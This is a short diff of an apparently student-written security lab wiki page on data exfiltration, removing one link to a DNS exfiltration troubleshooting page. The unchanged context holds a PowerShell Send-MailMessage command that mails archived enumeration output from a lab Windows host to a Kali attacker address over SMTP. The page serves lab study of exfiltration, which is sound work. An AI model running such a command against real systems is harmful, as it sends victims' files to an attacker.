@@ -79,7 +79,6 @@ Standard exfiltration over HTTP or Meterpreter's download channel can be detecte
    * `Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\archives\enum_out.tar.gz","C:\temp\archives\enum_out_7z.zip","C:\temp\archives\enum_out_pscompress.zip","C:\temp\archives\enum_out.cab" -SmtpServer 10.0.17.49 -Port 25`
 
 
-[DNS Troubleshooting](https://github.com/sophialevasseur/SEC-335/wiki/DNS-Exfiltration-Trouble-Shooting)
 
 # Resources: 
 * [Invisible Data Exfiltration Paths](https://www.threatngsecurity.com/glossary/invisible-data-exfiltration-paths)
